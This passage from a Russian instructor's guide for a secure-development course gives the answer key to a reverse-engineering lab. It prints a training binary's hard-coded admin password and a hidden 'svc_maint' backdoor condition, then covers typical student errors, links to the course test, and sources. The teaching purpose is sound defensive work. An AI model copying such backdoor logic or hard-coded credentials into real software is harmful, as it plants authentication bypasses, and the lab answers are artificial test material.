+<pre><code> 2000 01000200 61646d69 6e004164 6d316e2d  ....admin.Adm1n-
+ 2010 4c61622d 32303236 00737663 5f6d6169  Lab-2026.svc_mai
+ 2020 6e74006c 69627469 6e797061 72736520  nt.libtinyparse 
+ 2030 322e342e 31006167 656e7420 25732c20  2.4.1.agent %s, 
+ 2040 75706461 7465733a 2025730a 00757361  updates: %s..usa
+ 2050 67653a20 61757468 203c7573 65723e20  ge: auth &lt;user&gt; 
+ 2060 3c706173 73776f72 643e0061 63636573  &lt;password&gt;.acces
+ 2070 73206772 616e7465 64006163 63657373  s granted.access
+ 2080 2064656e 69656400 68747470 733a2f2f   denied.https://
+ 2090 75706461 7465732e 6578616d 706c652e  updates.example.
+ 20a0 6f72672f 6167656e 742f6368 65636b00  org/agent/check.</code></pre>
+</details>
+<div class="table-wrap"><table>
+<thead><tr><th>Адрес в листинге</th><th>Строка из дампа</th></tr></thead>
+<tbody>
+<tr><td class="hex">0x2004</td><td><code>admin</code></td></tr>
+<tr><td class="hex">0x200a</td><td><code>Adm1n-Lab-2026</code></td></tr>
+<tr><td class="hex">0x2019</td><td><code>svc_maint</code></td></tr>
+</tbody></table></div>
+<div class="ans">
+<p><strong>Логика функции.</strong> Первый аргумент (<code>rdi</code>) – имя пользователя, сохраняется в <code>rbp</code>; второй (<code>rsi</code>) – пароль, сохраняется в <code>r12</code>.</p>
+<ol>
+<li>Имя равно <code>admin</code> и пароль равен <code>Adm1n-Lab-2026</code> – вернуть 1.</li>
+<li>Иначе: имя равно <code>svc_maint</code>, длина пароля 8 байт (<code>cmp rax,0x8</code>; <code>strlen</code> считает байты до завершающего нуля) и первый символ пароля <code>0x23</code>, то есть «#» (<code>cmp BYTE PTR [r12],0x23</code>, <code>sete bl</code>) – вернуть 1.</li>
+<li>Во всех остальных случаях – 0.</li>
+</ol>
+<p><strong>Недекларированная возможность:</strong> служебная учётная запись <code>svc_maint</code> принимает любой пароль длиной ровно 8 байт, первый байт которого – 0x23, символ «#». Правильный вариант кода на C – тот, где для <code>svc_maint</code> проверяются длина пароля 8 и первый символ «#».</p>
+</div>
+<p><strong>Вопросы группе.</strong> Сколько времени ушло на 46 команд и сколько ушло бы на продукт? Как такое условие нашли бы в исходном тексте? Почему статический анализатор его не отметит? <span class="tag t-ech">Лектор курса Учебного центра «Эшелон»</span>Статический анализатор «<span class="v" data-src="ech">не особо в состоянии определить… что какая-то возможность не задекларирована… какой-то секретный режим</span>», поэтому нужен ручной анализ (лектор блока «Ручной анализ исходного кода», по материалам курса Учебного центра «Эшелон»).</p>
+<p><strong>Типичные ошибки.</strong> Находят пароль <code>admin</code> и останавливаются, не замечая второй ветки. Читают <code>0x23</code> как десятичное 23, а это код символа «#». Путают порядок аргументов. Считают условие безопасным, «раз пароль всё равно нужен».</p>
+<p><strong>Почему это не путь для разработчика.</strong> По Методике такие условия ищут при экспертизе кода (п. 4.4; цель исследований – выявить в том числе недекларированные возможности, п. 2.1). Разработчику проще не допустить их: в исходном тексте это две строки на C, которые видны на код-ревью. <span class="tag t-sci">Научная работа</span>Исследователи находят такие закладки и по бинарным файлам прошивок – значит, найдёт и атакующий (Thomas, Chothia, Garcia, 2017, <a href="https://doi.org/10.1007/978-3-319-66399-9_28" rel="noreferrer noopener" target="_blank">doi.org/10.1007/978-3-319-66399-9_28</a>; Shoshitaishvili et al., 2015, <a href="https://doi.org/10.14722/ndss.2015.23294" rel="noreferrer noopener" target="_blank">doi.org/10.14722/ndss.2015.23294</a>).</p>
+<p><strong>Закрыть день фразой</strong> (предложение автора): «Реверс разрешён, но дорог, лаборатории его не рекомендуют, а безопасная разработка делает его ненужным. Что делать вместо – раздел 2.9 раздатки».</p>
+
+<h2 id="test">6. Как связать практику с тестом</h2>
+<p>Тест идёт в конце третьей практики, около 30 минут, результат слушатель видит на странице и называет преподавателю. Перед тестом – пять минут на итог дня: формула, три умения слушателя и «что делать вместо».</p>
+<div class="table-wrap"><table>
+<thead><tr><th>Лабораторная</th><th>К каким вопросам теста готовит</th></tr></thead>
+<tbody>
+<tr><td>1, 6</td><td>Контроль предсобранного ПО (ГОСТ Р 56939-2024, п. 5.17), цели контролируемой сборки и контрольные суммы (Методика, ПОД.2), формуляр и акт отбора (приказ № 76, Положение № 55)</td></tr>
+<tr><td>2, 3</td><td>Форматы, сигнатуры, защитные механизмы и их признаки в ELF, защищённость бинарных файлов (примечание к п. 5.19.2.1)</td></tr>
+<tr><td>4</td><td>Повторяемость сборки: что требует ГОСТ Р 56939-2024 (п. 5.13.2.6 с примечанием) и что мешает побитовому совпадению</td></tr>
+<tr><td>5</td><td>ПОД.1 и ПОД.2 Методики, пороги 10 000 строк и 10 000 инструкций</td></tr>
+<tr><td>7</td><td>Компилятор как источник уязвимостей (ГОСТ Р 71206-2024)</td></tr>
+<tr><td>8</td><td>ЭКО и восстановленный код (Методика, п. 4.4), недекларированные возможности, требования к дизассемблеру</td></tr>
+</tbody></table></div>
+<p>По замыслу курса в тесте проверяется и главная мысль дня: на вопрос «запрещён ли реверс» правильный ответ – нет, но это крайняя и дорогая мера, РБПО делает её ненужной. После теста разобрать два-три вопроса с наибольшим числом ошибок и вернуть каждый к лабораторной и норме из таблицы.</p>
+
+<h2 id="fallback">7. Запасной план</h2>
+<div class="table-wrap"><table>
+<thead><tr><th>Что не работает</th><th>Что делать</th></tr></thead>
+<tbody>
+<tr><td>Сайт недоступен, нет сети</td><td>Открыть локальную копию: страница практики работает без сети, учебные файлы встроены в <code>assets/labdata.js</code>, внешних библиотек нет.</td></tr>
+<tr><td>Не считаются хеши в браузере</td><td>Сверять с эталонными значениями из разделов 4.2 и 4.4 этой методички; хеш показывает преподаватель со своего экрана.</td></tr>
+<tr><td>В учебном браузере отключён JavaScript или страница не загружается</td><td>Вести лабораторные с экрана преподавателя. Листинги лабораторных 7–8, журнал лабораторной 5, формуляр лабораторной 6 и все ответы есть в этой методичке.</td></tr>
+<tr><td>Не работает буфер обмена или скачивание</td><td>Скачивать ничего не нужно; ответ набрать вручную в чат курса.</td></tr>
+<tr><td>Не хватает времени</td><td>Лабораторные 2 и 5 показать с экрана преподавателя с вопросами группе, остальные выполнить в парах.</td></tr>
+<tr><td>Слушатели просят «живой» декомпилятор</td><td>Для практики он не нужен. Если внешние сайты в учебном браузере открыты, можно показать со своего экрана Compiler Explorer или Decompiler Explorer – только на учебных примерах: код уходит на чужой сервер. О Decompiler Explorer его авторы пишут: «<span class="v" data-src="doc">All submitted binaries are saved and made available to any of the authors of the tools used so they may improve their decompilers.</span>» (<a href="https://dogbolt.org/faq" rel="noreferrer noopener" target="_blank">dogbolt.org/faq</a>). Рабочие и чужие файлы туда не загружать.</td></tr>
+</tbody></table></div>
+
+<h2 id="sources">8. Источники</h2>
+<h3 id="src-norm">Нормативные документы</h3><ol><li>Методика выявления уязвимостей и недекларированных возможностей в программном обеспечении, утверждённая ФСТЭК России 12.05.2026 (выписка, 60 с.). Страницы в материале – по выписке; текстовый слой выписки искажён, цитаты сверены с изображением страниц. Копия выписки: <a href="https://d-russia.ru/wp-content/uploads/2025/12/metodicheskiy-dokument-ot-12-maya-2026-g.pdf" rel="noreferrer noopener" target="_blank">https://d-russia.ru/wp-content/uploads/2025/12/metodicheskiy-dokument-ot-12-maya-2026-g.pdf</a></li><li>ГОСТ Р 56939-2024 «Защита информации. Разработка безопасного программного обеспечения. Общие требования», введён взамен ГОСТ Р 56939-2016. Страницы в материале – по электронной копии стандарта из справочной системы КонсультантПлюс (40 с.), а не по официальному изданию. Карточка стандарта: <a href="https://protect.gost.ru/gost/details/f3818925-a96f-4f55-96e9-46b44720ee64" rel="noreferrer noopener" target="_blank">https://protect.gost.ru/gost/details/f3818925-a96f-4f55-96e9-46b44720ee64</a></li><li>ГОСТ Р 56939-2016 «Защита информации. Разработка безопасного программного обеспечения. Общие требования», утверждён приказом Росстандарта от 01.06.2016 № 458-ст; заменён ГОСТ Р 56939-2024.</li><li>ГОСТ Р 71206-2024 «Защита информации. Разработка безопасного программного обеспечения. Безопасный компилятор языков С/С++. Общие требования».</li><li>ГОСТ Р 34.11-2012 «Информационная технология. Криптографическая защита информации. Функция хэширования» (алгоритм «Стрибог»); в Методике обозначен как ГОСТ 34.11-2012. Карточка Росстандарта: <a href="https://protect.gost.ru/gost/details/89df2897-d0de-4015-a5b2-aee51b237a25" rel="noreferrer noopener" target="_blank">https://protect.gost.ru/gost/details/89df2897-d0de-4015-a5b2-aee51b237a25</a></li><li>Требования по безопасности информации, устанавливающие уровни доверия к средствам технической защиты информации и средствам обеспечения безопасности информационных технологий, утверждённые приказом ФСТЭК России от 02.06.2020 № 76 (выписка). Выписка – в редакции до изменений приказом ФСТЭК России от 11.06.2025 № 205; по информационному сообщению ФСТЭК России от 16.10.2025 № 240/24/5531 утратили силу только положения пп. 12.2–12.5 о едином реестре радиоэлектронной продукции, цитируемых абзацев это не касается.</li><li>Положение о системе сертификации средств защиты информации, утверждённое приказом ФСТЭК России от 03.04.2018 № 55 (в редакции приказов ФСТЭК России № 121 и № 172). Официальное опубликование приказа № 55: <a href="http://publication.pravo.gov.ru/document/0001201805140022" rel="noreferrer noopener" target="_blank">http://publication.pravo.gov.ru/document/0001201805140022</a></li><li>ГК РФ, ст. 1280, пп. 2–4 (КонсультантПлюс, редакция от 23.07.2025): <a href="https://www.consultant.ru/document/cons_doc_LAW_64629/3cbc9e0590122df6ade6baf1d39f9ee34411c24a/" rel="noreferrer noopener" target="_blank">https://www.consultant.ru/document/cons_doc_LAW_64629/3cbc9e0590122df6ade6baf1d39f9ee34411c24a/</a></li></ol><h3 id="src-ech">Материалы курса Учебного центра «Эшелон»</h3><ol><li>Курс Учебного центра «Эшелон» (группа компаний «Эшелон») по сертификации средств защиты информации: лектор Нелли Магакелова, лектор блока «Ручной анализ исходного кода». Открытых ссылок на материалы курса нет.</li></ol><h3 id="src-sci">Научные публикации</h3><ol><li>Lamb C., Zacchiroli S. Reproducible Builds: Increasing the Integrity of Software Supply Chains // IEEE Software. 2021. <a href="https://doi.org/10.1109/ms.2021.3073045" rel="noreferrer noopener" target="_blank">https://doi.org/10.1109/ms.2021.3073045</a></li><li>Hamer S. et al. Closing the Chain: How to reduce your risk of being SolarWinds, Log4j, or XZ Utils // ICSE-Companion. 2026. <a href="https://doi.org/10.1145/3744916.3773194" rel="noreferrer noopener" target="_blank">https://doi.org/10.1145/3744916.3773194</a></li><li>Thomas S. L., Chothia T., Garcia F. D. Stringer: Measuring the Importance of Static Data Comparisons to Detect Backdoors and Undocumented Functionality // Lecture Notes in Computer Science. 2017. <a href="https://doi.org/10.1007/978-3-319-66399-9_28" rel="noreferrer noopener" target="_blank">https://doi.org/10.1007/978-3-319-66399-9_28</a></li><li>Shoshitaishvili Y. et al. Firmalice – Automatic Detection of Authentication Bypass Vulnerabilities in Binary Firmware // NDSS 2015. <a href="https://doi.org/10.14722/ndss.2015.23294" rel="noreferrer noopener" target="_blank">https://doi.org/10.14722/ndss.2015.23294</a></li></ol><h3 id="src-tools">Документация, инструменты и учебные данные</h3><ol><li>Buildography – трассировщик сборки, ИСП РАН. Статья в Трудах ИСП РАН: <a href="https://doi.org/10.15514/ISPRAS-2024-36(5)-2" rel="noreferrer noopener" target="_blank">https://doi.org/10.15514/ISPRAS-2024-36(5)-2</a></li><li>explicit_bzero(3) – Linux manual page: <a href="https://man7.org/linux/man-pages/man3/explicit_bzero.3.html" rel="noreferrer noopener" target="_blank">https://man7.org/linux/man-pages/man3/explicit_bzero.3.html</a></li><li>Decompiler Explorer, раздел вопросов и ответов: <a href="https://dogbolt.org/faq" rel="noreferrer noopener" target="_blank">https://dogbolt.org/faq</a></li><li>Учебные программы и данные практики (<code>auth</code>, <code>echo-hardened</code>, <code>echo-plain</code>, <code>version-*</code>, <code>wipe</code>, <code>crc</code>, учебный журнал сборки, учебный формуляр) подготовлены автором для занятия; бинарные файлы собраны gcc 13.3.0 в Ubuntu 24.04. Значения в этой методичке сверены с выводом readelf и objdump по этим файлам.</li></ol>
+<a class="to-toc" href="#toc">К оглавлению</a></main>
+</body>
+</html>
